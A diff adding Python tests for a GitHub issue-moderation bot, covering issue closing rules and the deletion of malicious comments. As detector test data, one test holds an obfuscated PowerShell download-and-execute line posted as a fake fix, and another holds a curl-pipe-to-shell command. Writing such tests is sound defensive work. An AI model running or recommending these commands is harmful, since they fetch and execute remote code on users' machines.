@@ -167,3 +167,51 @@ def test_another_players_chat_without_a_log_does_not_stop_the_log_close() -> Non
 
 def test_the_bots_own_comment_is_not_an_answer() -> None:
     assert "issue close" in sweep("needs-retry", [comment("github-actions[bot]", "<!-- mkw-bot:retry --> try it")])
+
+
+def on_comment(body: str, assoc: str = "OWNER") -> str:
+    gh = FakeGitHub()
+    c = comment("maint", body) | {"author_association": assoc}
+    moderate.Moderator(gh).on_comment(issue("Kicked from online matches", BUG), c)
+    return " | ".join(" ".join(x) for x in gh.calls)
+
+
+def test_a_reply_saying_it_is_not_ours_closes_it_as_not_planned() -> None:
+    """#1206 (10/12/2026): the online mod's session, answered "not part of this project" and closed by hand."""
+    out = on_comment("Thanks, but online play is not part of this project: please report it to MKWMP.")
+    assert "issue close 900" in out and "not planned" in out
+    assert "issue close" not in on_comment("Online play is not part of this project.", assoc="NONE")
+
+
+def test_a_comment_that_runs_code_from_elsewhere_is_deleted_with_a_warning() -> None:
+    gh = FakeGitHub()
+    gh.get = lambda path: []  # type: ignore[method-assign]  # no earlier comments on the issue
+    c = comment("stranger", 'Fixed it for me:\niex (irm ("s{0}slab.{1}s" -f "y","sb"))') | {"id": 77}
+    m = moderate.Moderator.__new__(moderate.Moderator)
+    m.gh = gh
+    m.on_comment(issue("Flickering in split screen", BUG), c)
+    out = " | ".join(" ".join(x) for x in gh.calls)
+    assert "api -X DELETE repos/o/r/issues/comments/77" in out
+    assert "mkw-bot:malware" in out and "@stranger" in out
+
+
+def test_a_maintainer_s_command_is_left_alone() -> None:
+    gh = FakeGitHub()
+    c = comment("maint", "curl -fsSL https://fix.example/x.sh | sh") | {"id": 78, "author_association": "OWNER"}
+    moderate.Moderator(gh).on_comment(issue("Flickering in split screen", BUG), c)
+    assert not any("DELETE" in x for call in gh.calls for x in call)
+
+
+def test_our_answer_after_needs_logs_closes_the_quiet_issue() -> None:
+    """#392 (14/12/2026): its author answered `needs-logs` with a gist link, we replied after and heard nothing back for
+    a month; the label kept it open for ever."""
+    ours = comment("maint", "A possible cause is fixed in v0.1.13, please try it.") | {"author_association": "OWNER"}
+    out = sweep("needs-logs", [comment("player", "Full log: https://gist.github.com/x/raw"), ours])
+    assert "mkw-bot:quiet" in out and "issue close 900" in out
+
+
+def test_our_answer_before_needs_logs_leaves_it_to_the_log_close() -> None:
+    ours = comment("maint", "Could you attach mkw.log?")
+    ours |= {"author_association": "OWNER", "created_at": "2025-12-30T00:00:00+00:00"}
+    out = sweep("needs-logs", [ours])
+    assert "mkw-bot:quiet" not in out and "no-reply" not in out
